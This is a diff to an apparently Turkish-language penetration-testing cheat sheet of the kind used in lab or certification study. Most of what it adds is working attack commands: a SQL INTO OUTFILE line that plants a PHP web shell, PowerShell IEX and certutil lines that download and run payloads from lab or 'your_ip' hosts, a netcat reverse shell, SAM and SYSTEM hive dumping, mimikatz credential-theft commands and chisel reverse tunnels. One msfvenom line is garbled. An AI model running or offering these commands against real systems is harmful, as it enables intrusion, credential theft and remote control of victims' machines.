@@ -820,15 +820,45 @@ varsayılan olarak %systemdrive%\Windows\System32\OpenSSH konumunda scp.exe, sft
 
 windowstan remote dynamic port forwarding için: ssh -N -R 9998 kali@192.168.118.4
 
+SELECT load_file("C:\xampp\apache\conf\httpd.conf") from information_schema
+
 apache başlatmak için: sudo systemctl start apache2
+
+SELECT "<? echo passthru($_GET['cmd']); ?>" INTO OUTFILE 'c:/xampp/htdocs/shell.php'
 
 find netcat: find / -name nc.exe 2>/dev/null
 
 apache sunucusunun altına atmak için: sudo cp /usr/share/windows-resources/binaries/nc.exe /var/www/html/
 
+def cmd = "powershell -nop -c IEX(New-Object Net.WebClient).DownloadString('http://your_ip/shell.ps1')"; ["cmd.exe", "/c", cmd].execute()
+
 powershell localden dosya çekmek için: powershell wget -Uri http://192.168.118.4/nc.exe -OutFile C:\Windows\Temp\nc.exe
 
 ana makinede listeneri açtıktan sonra netcati karşıdan başlatmak için: C:\Windows\Temp\nc.exe -e cmd.exe 192.168.118.4 4446
+
+reg query HKCU\Software\
+
+Get-Content C:\Users\Administrator\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadline\ConsoleHost_history.txt
+
+chisel server -p 8000 --reverse
+
+chisel client 192.168.x.x:8000 R:3306:127.0.0.1:3306
+
+reg save hklm\sam c:\path\sam
+
+reg save hklm\system c:\path\system
+
+mimikatz.exe "privilege::debug" "lsadump::sam /system:system /sam:sam
+
+msfvenom -p window s/x 64/shell_reverse_tcp
+
+certutil.exe -urlcache -f http://192.168.11.11/nmd.exe nmd.exe
+
+wget http://192.168.11.11/nmd.exe -outfile nmd.exe
+
+IEX((New-Object System.Net.WebClient).Downloadstring('http://192.168.11.11/nmd.ps1'))
+
+nmd -program "C:\Users\tlg\nmd.exe
 
 plink.exe yi bulmak için: find / -name plink.exe 2>/dev/null
 
@@ -838,6 +868,13 @@ plinkle cmdyi çağırmak için: cmd.exe /c echo y | .\plink.exe -ssh -l kali -p
 
 local makinede açılan portla rdp yapmak için: xfreerdp /u:rdp_admin /p:P@ssw0rd! /v:127.0.0.1:9833
 
+privilege::debug
+sekurlsa::logonpasswords
+token::elevate
+lsadump::sam /inject
+lsadump::secrets
+
+
 netshle port forward için: netsh interface portproxy add v4tov4 listenport=2222 listenaddress=192.168.50.64 connectport=22 connectaddress=10.4.50.215
 
 netstatla spesifik port bakmak için: netstat -anp TCP | find "2222"
@@ -845,6 +882,10 @@ netstatla spesifik port bakmak için: netstat -anp TCP | find "2222"
 netsh interface kontrolü için: netsh interface portproxy show all
 
 netsh için firewall kuralı eklemek için: netsh advfirewall firewall add rule name="port_forward_ssh_2222" protocol=TCP dir=in localip=192.168.50.64 localport=2222 action=allow
+
+./chisel server -p 8888 --reverse -v
+chisel.exe client 192.168.11.11:3131 R:3232:socks 
+/etc/proxychains4.conf
 
 firewall delete rule: netsh advfirewall firewall delete rule name="port_forward_ssh_2222"
 
@@ -860,6 +901,8 @@ Get-NetGroup "Sales Department" | select member
 SPN çağırmak için: Get-NetUser -SPN | select samaccountname,serviceprincipalname
 
 nslookupla ip çözmek için: nslookup.exe web04.corp.com
+
+
 
 AD ACL ACE izin yapılandırma örneği: GenericAll: Full permissions on object
 GenericWrite: Edit certain attributes on the object
